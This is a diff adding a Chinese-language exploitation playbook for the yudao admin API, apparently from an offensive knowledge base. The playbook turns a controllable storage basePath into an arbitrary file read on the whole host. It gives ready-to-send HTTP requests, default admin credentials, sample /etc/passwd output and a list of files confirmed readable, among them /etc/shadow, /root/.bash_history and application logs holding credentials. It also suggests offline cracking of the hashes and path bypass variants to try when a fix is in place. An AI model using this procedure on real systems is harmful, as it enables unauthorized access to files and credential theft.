@@ -1,0 +1,52 @@
+# 芋道 yudao /admin-api/infra/file-config/create basePath 可控 → 整机任意文件读取
+
+## 原理
+芋道 yudao 的 infra 模块允许后台管理员通过 file-config/create 新建存储配置，LocalFileClientConfig 的
+basePath 完全由请求体控制且服务端不做路径规范/白名单校验。后续文件访问接口按
+`/admin-api/infra/file/<configId>/get/<相对路径>` 拼接 basePath 后直接读文件并回显全文。
+把 basePath 设为 "/" 即等价于整机任意文件读取；Java 进程为 root 时可读 /etc/shadow 等 root 专属文件。
+
+## 前置条件
+- 后台 super_admin 会话（token）。本类目标常见入口：/admin-api/system/auth/login 默认口令
+  admin/admin123 + 请求头 tenant-id: 1（见知识库弱口令条目「芋道 yudao 管理后台默认口令」）。
+- 每个请求必须带：Authorization: Bearer <SUPER_ADMIN_TOKEN> 与 tenant-id: <租户ID>（多租户头缺了就 401）。
+
+## 步骤 1：新建 basePath="/" 的本地存储配置
+POST /admin-api/infra/file-config/create HTTP/1.1
+Host: <TARGET>
+Authorization: Bearer <SUPER_ADMIN_TOKEN>
+tenant-id: 1
+Content-Type: application/json
+
+{"name":"probe-root","storage":10,"master":false,"config":{"@class":"cn.iocoder.yudao.module.infra.framework.file.core.client.local.LocalFileClientConfig","basePath":"/","domain":"https://<TARGET>"},"remark":"probe"}
+
+成功判据：{"code":0,"msg":"","data":<configId>} —— 记下 data 里的 configId（实测示例为 36）。
+注意 config.@class 必须是全限定类名 LocalFileClientConfig、storage=10（LOCAL 文件存储），
+否则创建出来的不是本地文件客户端，后续读取路由走错。
+
+## 步骤 2：经该配置读任意绝对路径（路径即接口路径）
+GET /admin-api/infra/file/<configId>/get/etc/passwd HTTP/1.1
+Host: <TARGET>
+Authorization: Bearer <SUPER_ADMIN_TOKEN>
+tenant-id: 1
+
+HTTP 200
+root:x:0:0:root:/root:/bin/bash
+bin:x:1:1:bin:/bin:/sbin/nologin
+...
+
+判据：返回目标机器文件全文（而非 JSON 错误码或上传目录列表）= 任意文件读取成立。
+
+## 实测已可读（进程为 root 时，危害=整机文件读取）
+- /etc/passwd —— HTTP 200 全文回显
+- /etc/shadow —— HTTP 200 全文回显，root 行形如 root:$1$<REDACTED>:20725:0:99999:7:::（$1$ MD5-crypt，可离线爆破）
+- /etc/hostname —— 如 VM-4-10-centos（顺带暴露云厂商主机命名规律）
+- /root/.bash_history
+- /data/wwwroot/<app>/api-admin/admin_out.log（应用运行日志，可翻凭据/内部接口）
+
+## 失败时常见原因
+- 401 / code=401：token 过期，或漏带 tenant-id 头（芋道多租户强制）。
+- code=403 或 create 返回权限错误：非 super_admin 角色无 infra 配置写权限，需先提权到超管。
+- 读到的是业务上传目录内容而非系统文件：该实例可能对 basePath 做了 normalize/限制，
+  可试 "./" 前缀、`/../` 变体、或改用 domain 字段跳转等变形；均不行则记为已修补。
+- create 成功但读文件 404/空回显：configId 与步骤 1 返回的 data 不一致（每个租户/环境配置 id 不同）。
